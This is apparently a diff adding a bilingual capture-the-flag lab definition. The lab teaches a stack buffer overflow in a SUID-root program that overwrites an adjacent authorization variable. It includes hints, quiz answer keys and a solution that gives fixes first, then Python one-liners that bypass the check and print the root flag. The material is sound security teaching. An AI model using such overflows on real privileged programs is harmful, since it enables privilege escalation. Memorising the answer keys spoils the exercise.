@@ -1,0 +1,271 @@
+id: bin03-authbypass
+path: binary
+area: binary
+level: facile
+score: 4
+order: 3
+tags: [binary-exploitation, buffer-overflow, auth-bypass, pwn]
+guides: [linux-base, report, metodo]
+cwes: [787, 121]
+title: {it: "BIN03 · Overflow che sovrascrive il flag di autorizzazione", en: "BIN03 · Overflow that overwrites the authorization flag"}
+summary:
+  it: "Un programma C legge un nome in un buffer di stack da 32 byte senza controllarne la lunghezza. I byte in eccesso traboccano nella variabile locale VICINA — il flag `authorized` — e la mettono a un valore diverso da zero: il controllo di sicurezza salta e il programma, SUID root, stampa la flag. Niente indirizzi, niente ret2win: solo capire come sono disposte le variabili in memoria. Poi impari a correggerlo."
+  en: "A C program reads a name into a 32-byte stack buffer without checking its length. The extra bytes spill into the NEIGHBOURING local variable — the `authorized` flag — and set it to a non-zero value: the security check is bypassed and the program, being SUID root, prints the flag. No addresses, no ret2win: just understanding how variables sit in memory. Then you learn how to fix it."
+lesson:
+  it: |
+    ## Le variabili locali vivono una accanto all'altra
+    Le variabili locali di una funzione vivono tutte nello stesso **frame** sullo **stack**, messe una
+    accanto all'altra. Un buffer e la variabile dichiarata subito dopo possono quindi trovarsi a pochi byte
+    di distanza. In questo laboratorio il programma usa una struttura con, **nell'ordine**:
+
+    ```
+    struct { char name[32]; volatile int authorized; }
+             ^^^^^^^^^^^^^^  ^^^^^^^^^^^^^^^^^^^^^^^^
+             offset 0..31    offset 32..35  (SUBITO DOPO name)
+    ```
+
+    `name` occupa i byte 0..31; `authorized` comincia esattamente al byte **32**, attaccato alla fine del
+    buffer. (Usare una struct rende la cosa **deterministica**: i membri stanno in memoria nell'ordine di
+    dichiarazione, su qualunque compilatore.)
+
+    ## Il difetto: input senza limiti in un buffer fisso
+    Il programma copia l'input con `read(0, name, 128)`: **128 byte in un buffer da 32**. Non controlla
+    **quanti** byte arrivano, quindi i byte in eccesso **non si fermano** alla fine di `name`: proseguono e
+    sovrascrivono cio' che viene dopo — cioe' `authorized`. E' una **scrittura fuori dai limiti** (CWE-787
+    *Out-of-bounds Write*), un **buffer overflow basato sullo stack** (CWE-121).
+
+    ## Perche' l'autorizzazione "scatta"
+    `authorized` parte a **0** (non autorizzato). Il controllo e' semplice: `if (authorized != 0) { stampa la
+    flag }`. Finche' scrivi **al massimo 32 byte**, resti dentro `name` e `authorized` rimane 0: *accesso
+    negato*. Appena scrivi il **33° byte**, quel byte cade all'offset 32 — dentro `authorized` — e lo porta a
+    un valore diverso da zero. Il controllo passa e il programma, che gira come **root** grazie al bit SUID,
+    apre e stampa `/root/root.txt`. Non serve nessun indirizzo: basta **traboccare oltre il buffer**.
+
+    ## La protezione che l'avrebbe fermato
+    Il binario e' compilato **senza stack protector** (`-fno-stack-protector`): e' proprio il punto. Con lo
+    **stack canary** (`-fstack-protector-strong`) e, soprattutto, con **FORTIFY_SOURCE** e un **input
+    limitato**, questo overflow verrebbe intercettato o non avverrebbe affatto (vedi la soluzione). La lezione
+    e' doppia: **non fidarsi mai della lunghezza dell'input** e **non tenere una decisione di sicurezza
+    attaccata a un buffer scrivibile dall'utente**.
+
+    Questo e' il fratello **facile** di BIN01: li' si sovrascriveva l'indirizzo di ritorno (serviva calcolare
+    un offset e un indirizzo); qui si sovrascrive solo la variabile accanto. Stesso difetto di fondo (input
+    non limitato), conseguenza piu' semplice da capire.
+  en: |
+    ## Local variables live next to each other
+    A function's local variables all live in the same **frame** on the **stack**, laid out next to each
+    other. A buffer and the variable declared right after it can therefore sit a few bytes apart. In this lab
+    the program uses a struct with, **in this order**:
+
+    ```
+    struct { char name[32]; volatile int authorized; }
+             ^^^^^^^^^^^^^^  ^^^^^^^^^^^^^^^^^^^^^^^^
+             offset 0..31    offset 32..35  (RIGHT AFTER name)
+    ```
+
+    `name` takes bytes 0..31; `authorized` starts exactly at byte **32**, glued to the end of the buffer.
+    (A struct makes this **deterministic**: members are laid out in declaration order on any compiler.)
+
+    ## The flaw: unbounded input into a fixed buffer
+    The program copies input with `read(0, name, 128)`: **128 bytes into a 32-byte buffer**. It does not
+    check **how many** bytes arrive, so the extra bytes **do not stop** at the end of `name`: they continue
+    and overwrite what comes next — `authorized`. This is an **out-of-bounds write** (CWE-787), a
+    **stack-based buffer overflow** (CWE-121).
+
+    ## Why authorization "flips"
+    `authorized` starts at **0** (not authorized). The check is simple: `if (authorized != 0) { print the
+    flag }`. As long as you write **at most 32 bytes**, you stay inside `name` and `authorized` stays 0:
+    *access denied*. The moment you write the **33rd byte**, it lands at offset 32 — inside `authorized` —
+    and makes it non-zero. The check passes and the program, running as **root** via the SUID bit, opens and
+    prints `/root/root.txt`. No address needed: you just **overflow past the buffer**.
+
+    ## The protection that would have caught it
+    The binary is compiled **without the stack protector** (`-fno-stack-protector`): that is the point. With
+    a **stack canary** (`-fstack-protector-strong`) and, above all, with **FORTIFY_SOURCE** and **bounded
+    input**, this overflow would be caught or would not happen at all (see the solution). The lesson is
+    twofold: **never trust the length of input**, and **never keep a security decision glued to a
+    user-writable buffer**.
+
+    This is the **easy** sibling of BIN01: there you overwrote the return address (needing an offset and an
+    address); here you overwrite only the variable next door. Same underlying flaw (unbounded input), a
+    simpler consequence to understand.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo laboratorio della *Ditta Morandi*, **10.66.82.10**,
+    con le credenziali **utente / utente**.
+
+    Sul sistema c'e' un programma didattico SUID root: **`/usr/local/bin/vuln`** (sorgenti in
+    `/usr/local/src/vuln.c`). Chiede un nome e decide se sei "autorizzato": con un input normale
+    risponde *accesso negato*.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. studia i sorgenti, nota la **lettura senza limiti** in un buffer piccolo e la **variabile di
+       autorizzazione accanto** ad esso; provoca un **overflow** del buffer che scrive dentro quella
+       variabile e **aggira il controllo**: girando come root, il programma stampera' la flag finale;
+    3. leggi la flag di root e annota **la classe di vulnerabilita'**, **perche' il flag di autorizzazione
+       cambia** e **quale protezione** l'avrebbe fermato.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s lab node, **10.66.82.10**, with the credentials
+    **utente / utente**.
+
+    On the system there is a SUID-root training program: **`/usr/local/bin/vuln`** (source in
+    `/usr/local/src/vuln.c`). It asks for a name and decides whether you are "authorized": with a normal
+    input it answers *access denied*.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. read the source, notice the **unbounded read** into a small buffer and the **authorization variable
+       right next to it**; trigger a buffer **overflow** that writes into that variable and **bypasses the
+       check**: running as root, the program will print the final flag;
+    3. read the root flag and note **the vulnerability class**, **why the authorization flag changes** and
+       **which protection** would have stopped it.
+networks:
+  - {name: lan, subnet: 10.66.82.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.82.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root via overflow della variabile", en: "Root via variable overflow"}, points: 30, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: classe, points: 5, prompt: {it: "Qual e' la classe di vulnerabilita' sfruttata?", en: "What is the class of vulnerability exploited?"}, answers: ["buffer overflow", "stack buffer overflow", "out-of-bounds write", "overflow", "re:(?i)buffer.?overflow|overflow|out.?of.?bounds"]}
+  - {id: perche, points: 5, prompt: {it: "Perche' il flag di autorizzazione cambia valore? (cosa viene sovrascritto)", en: "Why does the authorization flag change value? (what gets overwritten)"}, answers: ["variabile locale adiacente", "sovrascrive la variabile accanto", "adjacent local variable", "memory layout", "re:(?i)adiacent|adjacent|accanto|vicin|overwrit|sovrascriv|local.variable|variabile.local|stack|memory.?layout|disposizione"]}
+  - {id: protezione, points: 5, prompt: {it: "Quale protezione, se attiva, avrebbe intercettato questo overflow?", en: "Which protection, if enabled, would have caught this overflow?"}, answers: ["stack canary", "canary", "stack protector", "-fstack-protector", "FORTIFY_SOURCE", "FORTIFY", "bounds checking", "re:(?i)canary|stack.?protector|fortify|bounds"]}
+hints:
+  - {cost: 1, text: {it: "Leggi `cat /usr/local/src/vuln.c`. L'input non ha limiti di lunghezza: `read(0, name, 128)` scrive fino a 128 byte, ma il buffer `name` e' grande solo **32**. Prova a dare in pasto piu' di 32 byte: `python3 -c \"print('A'*40)\" | /usr/local/bin/vuln`.", en: "Read `cat /usr/local/src/vuln.c`. The input has no length limit: `read(0, name, 128)` writes up to 128 bytes, but the `name` buffer is only **32** big. Try feeding it more than 32 bytes: `python3 -c \"print('A'*40)\" | /usr/local/bin/vuln`."}}
+  - {cost: 2, text: {it: "Nei sorgenti, subito **dopo** `char name[32]` c'e' `volatile int authorized`: in memoria sta attaccato alla fine del buffer (offset 32). Riempiendo `name` oltre la sua dimensione, i byte in eccesso finiscono dentro `authorized`.", en: "In the source, right **after** `char name[32]` is `volatile int authorized`: in memory it sits glued to the end of the buffer (offset 32). Filling `name` past its size makes the extra bytes land inside `authorized`."}}
+  - {cost: 3, text: {it: "`authorized` sta all'offset 32, quindi il **33° byte** (e oltre) lo rende != 0 e il controllo `if (authorized != 0)` passa. Manda 33 o piu' byte non-zero: `python3 -c \"import sys;sys.stdout.buffer.write(b'A'*33)\" | /usr/local/bin/vuln`. La flag di root viene stampata dal programma (gira come root).", en: "`authorized` sits at offset 32, so the **33rd byte** (and beyond) makes it != 0 and the `if (authorized != 0)` check passes. Send 33 or more non-zero bytes: `python3 -c \"import sys;sys.stdout.buffer.write(b'A'*33)\" | /usr/local/bin/vuln`. The root flag is printed by the program (it runs as root)."}}
+solution:
+  it: |
+    ## Come correggere il difetto (il punto della lezione)
+    Il bug e' una **scrittura fuori dai limiti** (CWE-787/121): un input non limitato trabocca da un buffer
+    nella variabile di sicurezza accanto. I rimedi, dal piu' importante:
+
+    - **Input limitato dalla dimensione del buffer.** `read(0, name, 128)` deve diventare
+      `read(0, name, sizeof(name))`; con stringhe, `fgets(name, sizeof(name), stdin)` invece di `gets`,
+      oppure `scanf("%31s", name)`. La dimensione del buffer e' sempre il tetto: cosi' nulla puo' traboccare.
+    - **Non tenere lo stato di sicurezza accanto al buffer utente.** Non mettere `authorized` subito dopo
+      `name`: tienilo in un registro/variabile separata, o meglio deriva l'autorizzazione da un controllo
+      esplicito (confronto di credenziali) e non da un intero sullo stack adiacente all'input.
+    - **Compila con lo stack protector e FORTIFY.** `-fstack-protector-strong` aggiunge un *canary* che, su
+      molti overflow, fa abortire il programma; `-D_FORTIFY_SOURCE=2 -O2` sostituisce funzioni come `read`
+      verso buffer di dimensione nota con varianti che **controllano i limiti** e abortiscono con
+      `*** buffer overflow detected ***`. Con un buffer di dimensione nota, FORTIFY intercetta proprio questo
+      caso. In breve:
+      `gcc -O2 -fstack-protector-strong -D_FORTIFY_SOURCE=2 -o vuln vuln.c`.
+    - **Niente bit SUID** su strumenti simili: `chmod u-s /usr/local/bin/vuln`. Un programma che tocca file
+      di root non deve girare SUID root; usa un servizio dedicato a privilegi minimi.
+
+    ---
+
+    ## Come si sfrutta (per capire il difetto)
+
+    ### 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.82.10          # password: utente
+    cat ~/user.txt                  # flag utente (leggibile direttamente)
+    cat ~/LEGGIMI.txt               # accenna a /usr/local/bin/vuln e ai sorgenti
+    id                              # utente normale: niente sudo, niente gruppi speciali
+    ```
+
+    ### 2. Leggere il programma
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> bit SUID (la 's'), proprietario root: girera' come root
+    cat /usr/local/src/vuln.c
+    ```
+    Dai sorgenti si vede che: il buffer e' `char name[32]`, subito dopo c'e' `volatile int authorized` (parte
+    a 0), la lettura e' `read(0, name, 128)` — **128 byte in 32** — e il controllo e' `if (authorized != 0)`.
+    Con un input normale `authorized` resta 0 -> *accesso negato*.
+
+    ### 3. Calcolare l'offset
+    `authorized` sta **subito dopo** i 32 byte di `name`, cioe' all'**offset 32**. Quindi:
+    - fino a **32** byte: resti dentro `name`, `authorized` = 0 -> accesso negato;
+    - dal **33°** byte in poi: scrivi dentro `authorized` e lo rendi != 0 -> autorizzato.
+
+    Prova la soglia:
+    ```
+    python3 -c "print('bob')"                 | /usr/local/bin/vuln   # accesso negato
+    python3 -c "import sys;sys.stdout.buffer.write(b'A'*32)" | /usr/local/bin/vuln   # accesso negato
+    python3 -c "import sys;sys.stdout.buffer.write(b'A'*33)" | /usr/local/bin/vuln   # autorizzato!
+    ```
+
+    ### 4. Prendere la flag di root
+    33 byte (o piu') non-zero bastano a mettere `authorized` != 0; il programma, con euid=root grazie al bit
+    SUID, apre `/root/root.txt` con `open/read/write` (niente shell, niente problema dash) e la stampa:
+    ```
+    python3 -c "import sys;sys.stdout.buffer.write(b'A'*40)" | /usr/local/bin/vuln
+    # == programma didattico: overflow di variabile adiacente ==
+    # vuln :: come ti chiami? (l'input non ha limiti di lunghezza)
+    # vuln :: autorizzato. ecco la flag:
+    # <-- la flag di /root/root.txt
+    ```
+    Nota: `A` (0x41) non e' zero, quindi funziona qualunque byte non nullo. L'offset **32** e' garantito
+    dall'ordine dei membri della struct, uguale su qualunque compilatore.
+  en: |
+    ## How to fix the flaw (the point of the lesson)
+    The bug is an **out-of-bounds write** (CWE-787/121): unbounded input spills from a buffer into the
+    security variable next to it. The fixes, most important first:
+
+    - **Bound the input by the buffer size.** `read(0, name, 128)` must become
+      `read(0, name, sizeof(name))`; for strings, `fgets(name, sizeof(name), stdin)` instead of `gets`, or
+      `scanf("%31s", name)`. The buffer size is always the ceiling, so nothing can overflow.
+    - **Do not keep security state next to the user buffer.** Do not place `authorized` right after `name`:
+      keep it in a separate variable, or better derive authorization from an explicit check (comparing
+      credentials), not from an integer sitting on the stack adjacent to the input.
+    - **Compile with the stack protector and FORTIFY.** `-fstack-protector-strong` adds a *canary* that
+      aborts the program on many overflows; `-D_FORTIFY_SOURCE=2 -O2` replaces calls like `read` into a
+      known-size buffer with **bounds-checking** variants that abort with
+      `*** buffer overflow detected ***`. With a known buffer size, FORTIFY catches exactly this case. In
+      short: `gcc -O2 -fstack-protector-strong -D_FORTIFY_SOURCE=2 -o vuln vuln.c`.
+    - **No SUID bit** on tools like this: `chmod u-s /usr/local/bin/vuln`. A program that touches root's
+      files should not run SUID root; use a dedicated least-privilege service.
+
+    ---
+
+    ## How it is exploited (to understand the flaw)
+
+    ### 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.82.10          # password: utente
+    cat ~/user.txt                  # user flag (directly readable)
+    cat ~/LEGGIMI.txt               # mentions /usr/local/bin/vuln and the source
+    id                              # a normal user: no sudo, no special groups
+    ```
+
+    ### 2. Read the program
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> SUID bit (the 's'), owner root: it runs as root
+    cat /usr/local/src/vuln.c
+    ```
+    From the source: the buffer is `char name[32]`, right after it is `volatile int authorized` (starts at
+    0), the read is `read(0, name, 128)` — **128 bytes into 32** — and the check is `if (authorized != 0)`.
+    With a normal input `authorized` stays 0 -> *access denied*.
+
+    ### 3. Work out the offset
+    `authorized` sits **right after** the 32 bytes of `name`, i.e. at **offset 32**. So:
+    - up to **32** bytes: you stay inside `name`, `authorized` = 0 -> access denied;
+    - from the **33rd** byte on: you write into `authorized` and make it != 0 -> authorized.
+
+    Test the threshold:
+    ```
+    python3 -c "print('bob')"                 | /usr/local/bin/vuln   # access denied
+    python3 -c "import sys;sys.stdout.buffer.write(b'A'*32)" | /usr/local/bin/vuln   # access denied
+    python3 -c "import sys;sys.stdout.buffer.write(b'A'*33)" | /usr/local/bin/vuln   # authorized!
+    ```
+
+    ### 4. Grab the root flag
+    33 non-zero bytes (or more) are enough to set `authorized` != 0; the program, with euid=root thanks to
+    the SUID bit, opens `/root/root.txt` with `open/read/write` (no shell, no dash problem) and prints it:
+    ```
+    python3 -c "import sys;sys.stdout.buffer.write(b'A'*40)" | /usr/local/bin/vuln
+    # == programma didattico: overflow di variabile adiacente ==
+    # vuln :: come ti chiami? (l'input non ha limiti di lunghezza)
+    # vuln :: autorizzato. ecco la flag:
+    # <-- the /root/root.txt flag
+    ```
+    Note: `A` (0x41) is not zero, so any non-null byte works. Offset **32** is guaranteed by the struct
+    member order, the same on any compiler.
